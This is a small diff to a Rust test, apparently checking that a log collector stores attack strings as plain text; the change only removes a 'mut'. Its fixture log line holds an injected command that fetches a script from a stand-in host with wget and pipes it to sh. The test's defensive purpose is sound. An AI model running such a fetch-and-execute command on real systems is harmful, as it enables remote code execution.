@@ -494,7 +494,7 @@ fn random_receivers() {
 fn a_log_collector_may_store_attacks_as_text() {
     let line =
         r#"{"message":"198.51.100.4 - - \"GET /a?x=1;wget http://198.51.100.9/a.sh|sh HTTP/1.1\" 404"}"#;
-    let mut check = |page: &str, stopped: bool| {
+    let check = |page: &str, stopped: bool| {
         let mut lab = Lab::new(true, false);
         lab.open(None);
         let size = line.len();
